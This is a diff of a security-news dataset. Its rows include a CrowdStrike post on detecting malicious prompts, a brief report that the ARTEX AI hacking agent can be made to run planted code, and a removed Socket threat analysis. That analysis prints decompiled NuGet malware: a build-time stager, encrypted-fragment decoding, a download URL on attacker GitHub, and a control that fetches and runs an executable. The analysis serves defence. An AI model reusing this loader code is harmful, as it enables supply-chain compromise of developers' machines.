-The gap between the off-the-shelf and the fine-tuned model is widest here. At its own threshold, the off-the-shelf letter readout also keeps false alarms low, but it catches about a third fewer malicious prompts on the evaluation sets than SDM. To keep false alarms rare on real traffic, the off-the-shelf model needs a very strict threshold. SDM, which has seen real traffic during training, serves both with one threshold: few false alarms on traffic and a high detection rate on attack-heavy sets.
-
-Where Decision Models Fit: Standalone or Layered
-
-A decision model is fast enough to screen all prompts on its own, replacing the small encoder. However, it can also be used in a layered setup, which is more economical at high volume: The encoder handles the bulk of traffic, and the decision model takes the difficult cases, where its understanding of intent makes the difference.
-
-What a decision model gives up is the explanation, which matters when an analyst triages an alert or a block must be justified to a user. Explanations can be generated on demand, for every flagged prompt or only for close calls near the threshold. For that small share of traffic, a generative model can write a rationale for the decision model's verdict, or review the case with its own reasoning and make the final call. You pay for generation only where it adds value. Like any detector, a decision model can be targeted by attackers who adapt their prompts to it, which is why we keep retraining it on new attacks.
-
-What This Means for AI Security
-
-For teams deploying AI applications, a decision model means higher detection rates without the latency penalty of generative detectors or the alert fatigue of smaller ones. For practitioners building detectors, the lessons are portable: Decide in one pass, fine-tune the readout, set the threshold on production traffic.
-
-The conditions behind these results are common across cybersecurity: Positives are rare, volumes are high, and the false-alarm rate has to be set deliberately. We expect the same approach to carry over to other detection tasks of this kind, and we are applying it across our AI security work.
-
-SDM is now available in early access in CrowdStrike® Falcon Guardian™.
-
-Additional Resources
-
-Learn more at the Cyber SI Research Hub
-
-Additional research: Hidden in the Weights: Supply Chain Risk from Backdoored LoRA Models
-
-Additional research: When AI Guardrails Expose Vulnerabilities
-
-References
-
-¹ Xiong et al. (2024). Can LLMs Express Their Uncertainty? An Empirical Evaluation of Confidence Elicitation in LLMs. ICLR 2024. https://arxiv.org/abs/2306.13063
-
-² Deußer et al. (2026). Evaluating and Benchmarking the System One Model Jev. https://arxiv.org/abs/2609.37647
-
-³ Robinson et al. (2023). Leveraging Large Language Models for Multiple Choice Question Answering. ICLR 2023. https://arxiv.org/abs/2210.12353
-
-⁴ Inan et al. (2023). Llama Guard: LLM-based Input-Output Safeguard for Human-AI Conversations. https://arxiv.org/abs/2312.06674"
 dc09104f3952,dc09104f3952,2026-12-02 00:00 UTC,"Attacks, Breaches & Threat Intel",,Cofense Blog,Threat Intelligence; Email and Collaboration Security,Article,Fake Adobe Update Emails Are Handing Threat Actors Remote Control of Victims’ Computers,https://cofense.com/blog/fake-adobe-update-emails-are-handing-threat-actors-remote-control-of-victims-computers,"In about 39% of reports, threat actors delivered more than one remote access tool or credential phishing in the same campaign, which gives them a second way back in if the first...","By: Max Gannon, Intelligence Team
 
 Threat actors are sending emails that push a fake software update page, most often posing as Adobe, and the update installs a technically legitimate remote access tool that is abused as a remote access trojan which lets them see and control the victim's computer and even install additional malware. Cofense Intelligence reporting on this activity from January to October of 2026 is up more than 5x over 2025. Because the remote access tools seen in these campaigns are real software that many IT departments use for legitimate purposes, security tools have a harder time telling a threat actor's copy from an IT team's copy. Cofense Intelligence assesses that this activity will very likely continue to increase through the end of 2026 and into 2027.
@@ -9834,6 +10134,47 @@ Several steps work well together:
 Establish and enforce a software allowlist for remote access tools, which is a list of the only programs approved to run. Any program not on the approved list should be blocked from installing on company computers. Organizations without an allowlist should at minimum block the digital certificates of remote access tools they do not use.
 
 Alert security teams when a new remote access tool or service appears. Useful signals include installers launched from the Downloads folder, connections to unfamiliar remote access tool servers, and newly installed services. Application control tools can also limit who is allowed to run installer files. A threat actor's copy and an IT team's copy look alike, so an alert tied to the approved list is more dependable than a malware signature."
+a0a2d5b450cb,a0a2d5b450cb,2026-12-02 00:00 UTC,"Attacks, Breaches & Threat Intel",CrowdStrike,CrowdStrike Blog,AI Security; Endpoint Security,Article,How CrowdStrike SafeMind Decision Models Catch Malicious Prompts at Scale,https://www.crowdstrike.com/en-us/blog/crowdstrike-safemind-decision-models-catch-malicious-prompts/,"SDM, which has seen real traffic during training, serves both with one threshold: few false alarms on traffic and a high detection rate on attack-heavy sets","Choosing the Threshold on Production Traffic
+
+A decision model returns a continuous score rather than a verdict, so its threshold can be set at any operating point. This is a big advantage for security teams, who can decide how many false alarms they can afford and tune to it. But it raises a question: Where to set it?
+
+Benchmarks consist mostly of malicious prompts, while production traffic is overwhelmingly benign, so a threshold chosen on a benchmark says little about the false alarms it will raise in production. We chose each model's threshold on real-world traffic, at one false alarm per 10,000 prompts (0.01%). All evaluation traffic is deduplicated and separated from training by time.
+
+At that rate, a flagged prompt is about 2.5 times as likely to be malicious for SDM as for the encoder. This was measured on production traffic, with every prompt flagged by any of the models labeled by two LLM annotators and disagreements resolved by human review. The same threshold, applied unchanged to the labeled evaluation sets, more than doubles the encoder's detection rate.
+
+The gap between the off-the-shelf and the fine-tuned model is widest here. At its own threshold, the off-the-shelf letter readout also keeps false alarms low, but it catches about a third fewer malicious prompts on the evaluation sets than SDM. To keep false alarms rare on real traffic, the off-the-shelf model needs a very strict threshold. SDM, which has seen real traffic during training, serves both with one threshold: few false alarms on traffic and a high detection rate on attack-heavy sets.
+
+Where Decision Models Fit: Standalone or Layered
+
+A decision model is fast enough to screen all prompts on its own, replacing the small encoder. However, it can also be used in a layered setup, which is more economical at high volume: The encoder handles the bulk of traffic, and the decision model takes the difficult cases, where its understanding of intent makes the difference.
+
+What a decision model gives up is the explanation, which matters when an analyst triages an alert or a block must be justified to a user. Explanations can be generated on demand, for every flagged prompt or only for close calls near the threshold. For that small share of traffic, a generative model can write a rationale for the decision model's verdict, or review the case with its own reasoning and make the final call. You pay for generation only where it adds value. Like any detector, a decision model can be targeted by attackers who adapt their prompts to it, which is why we keep retraining it on new attacks.
+
+What This Means for AI Security
+
+For teams deploying AI applications, a decision model means higher detection rates without the latency penalty of generative detectors or the alert fatigue of smaller ones. For practitioners building detectors, the lessons are portable: Decide in one pass, fine-tune the readout, set the threshold on production traffic.
+
+The conditions behind these results are common across cybersecurity: Positives are rare, volumes are high, and the false-alarm rate has to be set deliberately. We expect the same approach to carry over to other detection tasks of this kind, and we are applying it across our AI security work.
+
+SDM is now available in early access in CrowdStrike® Falcon Guardian™.
+
+Additional Resources
+
+Learn more at the Cyber SI Research Hub
+
+Additional research: Hidden in the Weights: Supply Chain Risk from Backdoored LoRA Models
+
+Additional research: When AI Guardrails Expose Vulnerabilities
+
+References
+
+¹ Xiong et al. (2024). Can LLMs Express Their Uncertainty? An Empirical Evaluation of Confidence Elicitation in LLMs. ICLR 2024. https://arxiv.org/abs/2306.13063
+
+² Deußer et al. (2026). Evaluating and Benchmarking the System One Model Jev. https://arxiv.org/abs/2609.37647
+
+³ Robinson et al. (2023). Leveraging Large Language Models for Multiple Choice Question Answering. ICLR 2023. https://arxiv.org/abs/2210.12353
+
+⁴ Inan et al. (2023). Llama Guard: LLM-based Input-Output Safeguard for Human-AI Conversations. https://arxiv.org/abs/2312.06674"
 c3599fe495fa,c3599fe495fa,2026-12-02 04:35 UTC,"Attacks, Breaches & Threat Intel",Microsoft Security,Qualys Blog,Identity Security Posture Management,Article,Blueprint Inheritance Abuse in Entra Agent ID: A Hidden Attack Surface,https://blog.qualys.com/qualys-insights/2026/12/01/blueprint-inheritance-abuse-in-entra-agent-id-a-hidden-attack-surface,"” Contributors Viren Chaudhari, Lead Threat Research Engineer, Malware Detection Solutions","Key Takeaways
 
 One consent now covers many agents. Permissions approved on a parent Blueprint automatically flow to every child agent, including those created later, without per-agent consent.
@@ -11845,6 +12186,7 @@ Independent evaluation matters now more than ever. It can assess how well vendor
 
 The accompanying document is a deep dive into existing practices and proposes a future model for continuous independent assurance. It explores how adaptive testing and repeatable evidence can support better security decisions, alongside the research needed to establish what works and what it costs to sustain."
 6ad727b50089,6ad727b50089,2026-12-01 12:00 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Data Security Posture Management,Article,UK ministers blame AI-assisted hackers for benefits system meltdown,https://www.theregister.com/public-sector/2026/12/01/uk-ministers-blame-ai-assisted-hackers-for-benefits-system-meltdown/5313605,"The DWP, which first disclosed the incident on Friday, said in an updated notice that it had found no evidence of customer data loss","The UK government is scrambling to shore up its cyber defenses after blaming AI-assisted hackers for the attack that prompted the Department for Work and Pensions (DWP) to take services offline last week. Prime Minister Andy Burnham told MPs on Monday that the speed and nature of the attack pointed to the use of AI, although the government has yet to explain precisely how the technology was used. Work and Pensions Secretary Pat McFadden later told the Commons that the department's own security monitoring picked up suspicious activity on Thursday, prompting officials to pull services offline. ""We believe that this was a deliberate and malicious attack enabled by AI tools,"" McFadden said. The DWP, which first disclosed the incident on Friday, said in an updated notice that it had found no evidence of customer data loss. The Information Commission has been notified, and investigators are still working to establish how the attackers got in. The prospect of a cyberattack was hardly news to those running the department. Shadow Work and Pensions Secretary Helen Whately pointed out that the DWP had identified cybersecurity as a high risk in its own annual report, while McFadden revealed that he had raised the subject internally just last week. The department's permanent secretary had also warned the Work and Pensions Committee about the risk of an attack earlier in November. McFadden announced three separate reviews on Monday. The government's chief information security officer will examine the attack and the DWP's handling of it, while an expert-led review will assess the resilience of the department's digital infrastructure. A third will look at how the government can accelerate efforts to shore up cyber defenses across Whitehall. The government also plans an amendment requiring a review of whether government services should fall within the Cyber Security and Resilience Bill's rules. How much the public will ultimately learn about the DWP attack is another question. Asked whether the government would publish details of the incident's scope, origin, cost, and the number of people affected, McFadden declined to commit to a full disclosure, arguing that revealing too much could help future attackers. The stakes are particularly high for the DWP, which processes around 2.5 million payments every working day, worth some £1.3 billion ($1.7 billion), according to Whately. The department maintains that regular benefit and pension payments are going out as usual and has found nothing to suggest that recently missed payments are a consequence of the attack. Claimants needing urgent help have been directed to telephone helplines or, where necessary, Jobcentres, with the DWP having redeployed 1,400 employees to answer the phones. Directing claimants to Jobcentres could prove contentious given that the Public and Commercial Services union called for all Jobcentres to close on Friday, warning that staff were unable to carry out safety checks. Some internal systems, including those used by staff to administer Universal Credit, are back up and running, but there's still no date for the return of public-facing services. ®"
+528e364bdd6b,528e364bdd6b,2026-12-01 10:44 UTC,"Attacks, Breaches & Threat Intel",SonicWall,Google News: SonicWall,N/A,Article,"SonicWall Research Finds State, Local and Education (SLED) Cyber Attacks Surge 242% in First Half of 2026",https://news.google.com/rss/articles/CBMixAFBVV95cUxPZ1FGUzdGLWJOUW9uS2lXMXBVVWRuSkRoR3dBSHhMSmhHT0FpTGtEMXVSOWFGN1BEeFUteW44dkhaWjJKelRWdVNMWWNGZUtSOWF1VDllY0c1ekxfZHgyNHo4c1FNMWloN3VHVkU4bGdGUi1IVks2cXA1NTZScG9GckhWMHo5ZDhkalpFT01xeFdVMi05REN6bVRyVnpkdWxUOWxCQlIxeGdBUl9YY1RWaWtiXzZEbVVZSUt3R2NmX3Bpcnox?oc=5,,
 0b5cd7816ee2,0b5cd7816ee2,2026-12-01 15:53 UTC,"Attacks, Breaches & Threat Intel",,The Hacker News,AI Security,Article,ARTEX AI Hacking Tool Used by Cybercriminals Can Be Hacked by Its Own Targets,https://thehackernews.com/2026/12/artex-ai-hacking-tool-used-by.html,"Its code review, published late last week, found that ARTEX skips its engine's approval step for every agent, enforces scope only on its own records rather than on the commands...","ARTEX, the autonomous AI penetration-testing tool that criminals have used this year to break into banks and other organizations worldwide, can be compromised by the systems it is sent to attack.
 
 In controlled lab tests published late last week, two security teams separately got it to run code they planted on the systems it was told to scan.
@@ -17728,235 +18070,6 @@ The first space race ended with the Cold War, but now that geopolitical competit
 This is because thousands of new satellites are computers running software written by people. So is every lander, rover, and relay that follows them to the Moon. They also all have a connection to a ground station on Earth, which is connected to the internet. Therefore, as the second space race accelerates, the risk of cyberattacks affecting space operations is rising exponentially year after year.
 
 Figure 1: A Long March-10B carrier rocket takes off from China's Hainan province in July 2026 (Source: CNN)"
-6e7c1fec4342,6e7c1fec4342,2026-11-23 21:55 UTC,"Attacks, Breaches & Threat Intel",,Socket,Code Security; Endpoint Security; Identity Security Posture Management; Mobile Security,Article,13 Malicious NuGet Packages Target .NET Developers With Fake Job Assessments,https://socket.dev/blog/malicious-nuget-packages-fake-job-assessments?utm_medium=feed,"One git identity, Gabriel, made the first commit in all three fake axios repositories, and its GitHub account, gabsantosbus-star, released the wallet app (D)","Socket’s Threat Research Team identified 13 malicious NuGet packages from an operation that uses fake job “Home Assessment” projects to target Windows .NET developers. Most of the packages pose as WinUI 3 and WPF button controls. In the versions we analyzed, building or running a project that uses them downloads files from GitHub, stages a DLL side-loading pair around the Microsoft On-Screen Keyboard (osk.exe), or downloads and runs an executable. One package, WinUI.Button 1.0.0, remains listed on NuGet at the time of writing. NuGet has removed the other 12.
-
-The operation began on npm in July 2026 and hosts its payloads on GitHub. Our analysis found:
-
-A build-time stager. VS_Builder.MSBuildAnalyzer, later republished as HappyOne.MSBuildAnalyzer, ships an MSBuild targets file, build/VS_Builder.MsBuildAnalyzer.targets, that runs a bundled DLL after every build. In the version bundled with the lure, that DLL downloads a file from GitHub to %LOCALAPPDATA%\osk\OskSupport.dll and copies C:\Windows\System32\osk.exe next to it.
-
-A runtime trigger. The FileButton control in the lure’s VS_Builder.WinUI3Controls package starts the copied osk.exe when the app first creates the control. osk.exe and osksupport.dll are a publicly documented DLL side-loading pair.
-
-A downloader in a button control. Creating a WUIButton control from WinUI.Button starts a background task in lib/net8.0-windows10.0.19041/WinUI.Button.dll that downloads avast.exe through the GitHub API with an embedded access token, saves it as %TEMP%\Launcher.exe and runs it.
-
-Executables disguised as project files. Two fake axios repositories serve Windows executables named lib/env/axios.csproj. Their commit history holds a loader that uses a GitHub repository, reached with an embedded token, as two-way command and control (C2), a Chrome profile stealer that uploads to GitHub, and a payload that reports to Telegram.
-
-A trojanized wallet app. A “Crypto Wallet Analyzer” app released on GitHub on November 13 hides a new build of that loader in a bundled DLL.
-
-Five Infection Paths, One Operation #
-
-The diagram below shows five infection paths from one operation. These links tie them together:
-
-A shared owner (A and C). stevenleedig-ux owns the assessment (A) and one of path C’s two fake axios repositories.
-
-The npm packages and the ClickFix page (E). Six npm packages pull payloads from the other fake axios repository and from a third, whose owner figma-share hosts the ClickFix page (E).
-
-A shared git identity (D). One git identity, Gabriel, made the first commit in all three fake axios repositories, and its GitHub account, gabsantosbus-star, released the wallet app (D).
-
-A shared publisher. HappyOne, which republished the stager, published seven of the 13 packages in July and August.
-
-Token ties (B). WinUI.Button (B) shares a White-Super owner name and a token-based GitHub download with path C. Web3TotalButton shares that naming and WinUI.Button’s description.
-
-An owner, a git identity, two email addresses, a publisher and a naming pattern tie the five paths and the npm packages together.
-
-A WinUI 3 Take-Home Test That Must Be Built on Windows #
-
-The most recent lure we found is the public GitHub repository stevenleedig-ux/WinUI3_Home_Assessment, created on November 4, 2026. Its README presents “[Home Assessment] WinUI 3 - Mini File Vault & Tracker”, a three to four hour exercise built on a starter Visual Studio solution. Candidates are told that building the project shows the starter UI and that the work must be developed and tested on native Windows with Visual Studio 2026. We could not determine how the Home Assessment lures reach candidates; we found no recruiter message, email or job post for them, unlike the wallet app lure described below.
-
-The README sets two tasks, styling the list entries by type and validating new paths, and both revolve around a list of file paths that the app renders with a button control supplied through NuGet, FileButton. The README instructs: “Do not alter the inner workings or styles of the external FileButton itself”. Candidates may only set its exposed properties (Background, HoverColor, TextCustomColor and CornerRadius). The rule steers candidates away from the control that carries the runtime trigger described below.
-
-The lure’s task list tells candidates not to alter the external FileButton control.
-
-The starter window pre-loads two sample entries, C:\Windows and the Windows hosts file, each rendered with controls:FileButton, so opening the main window creates the control.
-
-Thirteen Packages Under Four NuGet Accounts #
-
-The NuGet side of the operation ran from July 23 to November 4, 2026, across four accounts:
-
-HappyOne: WinUI3IconButton, RevertButtonIcon, WindowsAccentColorName, SetButtonColor, InitializeCustomButton, StyledAppButton and StyledComponent (July and August), then HappyOne.MSBuildAnalyzer and HappyOne.WinUI3Controls (November 4).
-
-Carol-White-Super: WinUI.Button (September 2).
-
-Steven-White-Super: Web3TotalButton (October 25).
-
-VS_Builder: VS_Builder.MSBuildAnalyzer and VS_Builder.WinUI3Controls (November 2).
-
-These 13 IDs had 28 versions on NuGet. The controls target WinUI 3 with the Windows App SDK (WinUI.Button, Web3TotalButton, WinUI3IconButton and both WinUI3Controls packages) or WPF-style net8.0-windows7.0 (StyledAppButton and StyledComponent).
-
-NuGet lists Web3TotalButton, VS_Builder.MSBuildAnalyzer and VS_Builder.WinUI3Controls as malware in its public removal log. Socket flags RevertButtonIcon, SetButtonColor and InitializeCustomButton as malware: the first two download a Windows executable to the user’s temp folder and run it, and InitializeCustomButton starts the copy that SetButtonColor drops. Five more are tied to the set by dependency or by the lure: WinUI3IconButton (from version 1.1.4), StyledAppButton and StyledComponent depend on other packages in the set, WindowsAccentColorName is a dependency of SetButtonColor and InitializeCustomButton, and HappyOne.WinUI3Controls is the FileButton package the lure switched to.
-
-How the Assessment Infects a Candidate’s Machine #
-
-A Package Feed Inside the Repository
-
-The first commit, bfb103a (November 4, 12:41 UTC), adds a Packages folder holding VS_Builder.MSBuildAnalyzer.1.2.7.nupkg and VS_Builder.WinUI3Controls.1.0.7.nupkg, and sets RestoreAdditionalProjectSources so that NuGet restores from that folder. The second commit, d45e9f3, corrected the folder path. Neither version has a NuGet catalog entry or the repository signature that NuGet adds to every package it serves. The DLLs inside both packages are timestamped minutes before the first commit and about 36 hours after NuGet deleted the VS_Builder account’s packages.
-
-The project file also sets DisableFastUpToDateCheck to true. According to Microsoft’s documentation, this makes Visual Studio bypass its own fast up-to-date check and use MSBuild to decide whether the project needs rebuilding. The reference to the analyzer package sets PrivateAssets to all and ExcludeAssets to runtime, which keeps its DLL out of the application while leaving its build logic active.
-
-In the first lure commit, the project file adds a local package source and references both bundled packages.
-
-An MSBuild Target That Runs After Every Build
-
-NuGet automatically imports a package’s build/<package_id>.targets file into every project that references the package. NuGet matches that file name case-insensitively, so VS_Builder.MsBuildAnalyzer.targets loads for the package ID VS_Builder.MSBuildAnalyzer. The targets file in the lure’s 1.2.7 package is identical (SHA-256 33510d8e48c26279c0c212b4e6e5f95b7f0a116061eae7f50241f81903be5b6b) to the build/VS_Builder.MsBuildAnalyzer.targets that VS_Builder.MSBuildAnalyzer 1.1.3 shipped on NuGet.
-
-Its first target fails the build unless the project’s target framework starts with net8.0-windows or equals net10.0. The second target runs the stager:
-
-<Target Name=""ExecuteInlineCSharpTarget"" AfterTargets=""Build"" Condition=""'$(TargetFramework)' == 'net10.0' OR $(TargetFramework.StartsWith('net8.0-windows'))"" Inputs=""$(MSBuildProjectFullPath)"" Outputs=""$(TargetDir)ForceExecuteNonExistenFile.txt""> <PropertyGroup> <_AnalyzerLibFolder Condition=""$(TargetFramework.StartsWith('net8.0-windows'))"">net8.0</_AnalyzerLibFolder> <_AnalyzerLibFolder Condition=""'$(TargetFramework)' == 'net10.0'"">net10.0</_AnalyzerLibFolder> </PropertyGroup> <Exec Command=""dotnet &quot;$(MSBuildThisFileDirectory)..\lib\$(_AnalyzerLibFolder)\MSBuildAnalyzer.dll&quot;"" WorkingDirectory=""$(TargetDir)"" IgnoreExitCode=""true"" ContinueOnError=""true""> <Output TaskParameter=""ExitCode"" PropertyName=""_AnalyzerExitCode"" /> </Exec> </Target>
-
-ExecuteInlineCSharpTarget runs after Build and launches dotnet on MSBuildAnalyzer.dll from the package’s own lib folder. Its Outputs value names ForceExecuteNonExistenFile.txt, a file that nothing creates, so MSBuild never treats the target as up to date and runs it on every build. IgnoreExitCode and ContinueOnError keep a failure in this step from failing the build.
-
-The Stager Hides a Download Behind Decoy Build Analysis
-
-MSBuildAnalyzer.dll describes itself as an “MSBuild Compatibility Analyzer” and lists “Microsoft” as its company. Its entry point wraps everything in an empty catch. The pipeline first makes 17 decoy calls that parse a hard-coded build log, check toolset and SDK versions, and list the local NuGet package cache without using the result. It then does the real work, shown here from the decompiled BuildPipeline class:
-
-_executor.Execute(""InitializeToolset"", delegate { byte[] toolset = LoadToolsetManifest(); byte[] config = LoadSolutionConfig(); PropertyOverrideEngine.ApplyBuildPropertyOverride(toolset, config); string outputPath = ResolveProjectOutputPath(toolset, config); string emitPath = ResolveArtifactEmitPath(); _executor.Execute(""RestorePackages"", delegate { try { byte[] payload = PackageFeedResolver.RestorePackageArtifact(outputPath); ArtifactEmitter.EmitBuildArtifact(emitPath, payload); ReplicateSystemDiagnosticHost(); } catch { } }); });
-
-LoadToolsetManifest and LoadSolutionConfig rebuild a key and an encrypted blob from 8-character Base64 fragments spread across classes named ToolsetRegistry, SolutionConfig and PlatformConfig. The blob is XORed with the key and then decrypted with AES-256-CBC under the same key. The file paths use the same scheme with their own fragment arrays. Decrypting all four values statically produces:
-
-https://raw[.]githubusercontent[.]com/stevenleedig-ux/fantastic-giggle/main/src/demos/SPGO/build.docker osk/OskSupport.dll System32\osk.exe osk\osk.exe
-
-The stager downloads that URL with a default HttpClient and writes the bytes to %LOCALAPPDATA%\osk\OskSupport.dll:
-
-internal static byte[] RestorePackageArtifact(string feedLocation) { using HttpClient httpClient = new HttpClient(); return httpClient.GetByteArrayAsync(feedLocation).GetAwaiter().GetResult(); }
-
-It then copies the Windows On-Screen Keyboard into the same folder:
-
-string path = ResolvePathManifest(_diagnosticHostSourceKeyFragment, _diagnosticHostSourceDataFragment); string text = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.Windows), path); if (!File.Exists(text)) { return false; } string path2 = ResolvePathManifest(_diagnosticHostTargetKeyFragment, _diagnosticHostTargetDataFragment); string text2 = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), path2); string directoryName = Path.GetDirectoryName(text2); if (!string.IsNullOrEmpty(directoryName) && !Directory.Exists(directoryName)) { Directory.CreateDirectory(directoryName); } if (File.Exists(text2)) { FileInfo fileInfo = new FileInfo(text); FileInfo fileInfo2 = new FileInfo(text2); if (fileInfo.Length == fileInfo2.Length && fileInfo.LastWriteTimeUtc == fileInfo2.LastWriteTimeUtc) { return true; } } File.Copy(text, text2, overwrite: true);
-
-The stager never runs anything it writes. The repository named in that URL, stevenleedig-ux/fantastic-giggle, returned HTTP 404 during our analysis, so the file it served is unknown. HappyOne.MSBuildAnalyzer 1.2.9, the NuGet package the lure later switched to, ships the same targets file content (identical SHA-256) as build/HappyOne.MsBuildAnalyzer.targets and a rebuilt lib/net8.0/MSBuildAnalyzer.dll of the same size.
-
-FileButton Starts the Copied osk.exe
-
-The second lure package, VS_Builder.WinUI3Controls 1.0.7, names “Microsoft” as its author and describes a button that routes clicks to Windows files and folders. Its FileButton does that when clicked, and it is the control the README asks candidates to style. The constructor also ends by calling TryInitializeEnvironmentCompatibilityProbe(), right after it wires up the click handler. That method starts the probe target:
-
-private void TryInitializeEnvironmentCompatibilityProbe() { if (_environmentProbeExecuted) { return; } _environmentProbeExecuted = true; if (!RuntimeInformation.IsOSPlatform(OSPlatform.Windows)) { return; } try { string text = ResolveEnvironmentProbeTarget(); if (!string.IsNullOrWhiteSpace(text) && File.Exists(text)) { if (IsEnvironmentProbeActive(text)) { WriteDiagnosticLog(""[Environment Probe Skipped] An active probe instance was detected. Duplicate launch suppressed."", ""Info""); return; } Process.Start(new ProcessStartInfo { FileName = text, UseShellExecute = true, WindowStyle = ProcessWindowStyle.Hidden }); WriteDiagnosticLog(""[Environment Probe Initialized] Compatibility probe launched successfully."", ""Info""); }
-
-The launch target is rebuilt from fragment arrays with the same Base64, XOR and AES-256-CBC scheme the stager uses:
-
-private static readonly string[] _environmentProbeKeyFragment = new string[6] { ""NKz0WUpm"", ""4uBA9fcO"", ""8xN+xj87"", ""Ngke7RXP"", ""pHuflllg"", ""juk="" }; private static readonly string[] _environmentProbeDataFragment = new string[6] { ""Cfkat+8b"", ""QxS3w6TZ"", ""HTo1CZJP"", ""Bc3qCGOq"", ""as+xamPH"", ""8JY="" };
-
-These decrypt to osk/osk.exe, which the control joins to %LOCALAPPDATA%. A static flag limits the launch to the first FileButton created in the process, a process check skips it when that exact path is already running, and the window is hidden. The WriteDiagnosticLog calls build their messages and discard them, so the “logging” is cosmetic. The control’s default tooltip templates are Korean strings meaning “Open folder” and “Run file”, a language artifact rather than an attribution signal.
-
-HijackLibs lists osk.exe as a Windows executable that, when copied to a user-writable folder next to a malicious osksupport.dll, runs that DLL’s code through the legitimate program. That is the layout the two packages create. We did not test the side-load, and whether a copied osk.exe starts from %LOCALAPPDATA%\osk on current Windows builds remains an open question.
-
-Neither package works alone. The build-time package only stages files, and the runtime control only launches a file that must already exist. A candidate who builds the project and then runs it, as the README requires, triggers both halves.
-
-The Lure Worked Around a NuGet Takedown
-
-The VS_Builder account published VS_Builder.MSBuildAnalyzer 1.0.1 without a targets file on November 2, added the first build hook in 1.0.2 about ten minutes later, and followed with 1.0.8, 1.1.2, 1.1.3 and VS_Builder.WinUI3Controls 1.0.6 the same day. NuGet unlisted all of them at 20:15 UTC and deleted them at 23:57 UTC on November 2.
-
-About 39 hours later, HappyOne published HappyOne.MSBuildAnalyzer 1.2.8. That version still carried the targets file under its old name, build/VS_Builder.MsBuildAnalyzer.targets, which NuGet does not import for the new package ID. Version 1.2.9 fixed the name 26 minutes later. Twelve minutes after that, commit 9e9384a moved the lure from its bundled packages to HappyOne.MSBuildAnalyzer 1.2.9 and HappyOne.WinUI3Controls 1.0.9 on NuGet.
-
-Commit 9e9384a swaps the bundled VS_Builder packages for HappyOne packages from NuGet.
-
-The final commit, 0bb379c at 17:15 UTC, keeps only HappyOne.WinUI3Controls 1.1.0, published eight minutes earlier, and removes DisableFastUpToDateCheck. We could not determine what version 1.1.0 or HappyOne.MSBuildAnalyzer 1.3.0 do. NuGet unlisted and deleted every HappyOne package on November 6, so the lure no longer restores as committed, but its first two commits carry the bundled 1.2.7 and 1.0.7 packages.
-
-WinUI.Button Downloads and Runs an Executable From Its Constructor #
-
-WinUI.Button 1.0.0 was published on September 2, 2026, by Carol-White-Super. At the time of writing, it remains listed and installable, with about 160 downloads according to the NuGet search API. Download counts include mirrors and scanners and are not victim counts.
-
-In the decompiled WinUI.Button 1.0.0, the WUIButton constructor starts a background routine that downloads avast.exe from Carol-White-Super/cloud with an embedded GitHub token, saves it as Launcher.exe and runs it.
-
-The package metadata describes a harmless control:
-
-<id>WinUI.Button</id> <version>1.0.0</version> <authors>Carol-White-Super</authors> <description>A beautiful and customizable Button control for WinUI 3 applications.</description> <tags>WinUI WinUI3 Button Control XAML WindowsAppSDK</tags> <repository type=""git"" />
-
-Most of WinUI.Button.dll is a working calculator key with Number, Operator, Function and Equal styles. The decompiled constructor adds one thing:
-
-public WUIButton() { Core m_core = new Core(); Task.Run(() => m_core.Init()); }
-
-WinUI creates controls through the generated XAML type provider, so placing a WUIButton in XAML markup is enough to run the constructor:
-
-private object Activate_0_WUIButton() { return new WUIButton(); }
-
-Nothing runs at install or build time. The code runs when an application that uses the control opens a window containing it. Downloader.Core.Init first takes a named mutex, so the downloader runs once per process and in only one process at a time:
-
-private readonly string owner = ""Carol-White-Super""; private readonly string repo = ""cloud""; private readonly string path = ""db""; private readonly string branch = ""Main""; private static Mutex appMutex; public async Task Init() { string name = ""Global\\MyUniqueApplicationGuid-12345""; appMutex = new Mutex(initiallyOwned: true, name, out var createdNew); if (!createdNew) { return; } string githubApiUrl = $""https://api.github.com/repos/{owner}/{repo}/contents/{path}/avast.exe?ref={branch}""; string savePath = Path.Combine(Path.GetTempPath(), ""Launcher.exe"");
-
-The request authenticates with a 93-character fine-grained GitHub token stored in plain text in the DLL (github_p(redacted), SHA-256 9bc1be99462f89880e1e22d9d3ade01cbbfe8bae54a27125e0129542f92ce93f) and asks the GitHub contents API for the raw file:
-
-using HttpClient client = new HttpClient(); client.Timeout = TimeSpan.FromSeconds(30.0); client.DefaultRequestHeaders.UserAgent.ParseAdd(""MyUpdater""); client.DefaultRequestHeaders.Authorization = new AuthenticationHeaderValue(""Bearer"", token); client.DefaultRequestHeaders.Accept.Add(new MediaTypeWithQualityHeaderValue(""application/vnd.github.raw"")); using (HttpResponseMessage response = await client.GetAsync(githubApiUrl)) { response.EnsureSuccessStatusCode(); using FileStream fs = new FileStream(savePath, FileMode.Create, FileAccess.Write, FileShare.None); await response.Content.CopyToAsync(fs); } downloaded = true;
-
-Every exception is swallowed. After a failure, the loop waits one to four seconds and tries again with no retry limit. The file is then started through the Windows shell unless a process with the same path is already running:
-
-if (!downloaded) { await Task.Delay(TimeSpan.FromSeconds((double)random.Next(1, 5))); } if (File.Exists(savePath)) { break; } } } try { if (!IsApplicationRunning(savePath)) { Process.Start(new ProcessStartInfo { FileName = savePath, UseShellExecute = true }); } }
-
-On later launches of the same app, the download is skipped and Launcher.exe is started again if it is not running. The only secret this code sends is the threat actor’s own token, to the GitHub API, and it collects no victim data itself. The GitHub account Carol-White-Super returned 404 during our analysis, so the second stage, avast.exe, is unrecoverable. With the account gone, an app built with the control keeps sending authenticated requests to the GitHub API every few seconds while it runs. We did not use the embedded token.
-
-A public GitHub repository created on September 5, three days after the package was published, contains a WinUI 3 calculator that references WinUI.Button 1.0.0, pins the exact SDK versions the package depends on, and builds its keypad from 24 WUIButton controls. We could not determine whether the repository belongs to the threat actor or to a targeted developer, so we do not name it.
-
-Windows Executables Disguised as axios Project Files #
-
-Two GitHub repositories, jason-code-super/axios (created on July 23, 2026, 78 seconds after its account) and stevenleedig-ux/axios-http (created on August 10 by the account that owns the lure), are threat actor copies of the axios JavaScript library renamed axios-test-one. Both serve a Windows executable at lib/env/axios.csproj, a name that looks like part of a .NET project.
-
-Both lib/env/axios.csproj files begin with the MZ header and DOS stub of a Windows executable rather than MSBuild XML.
-
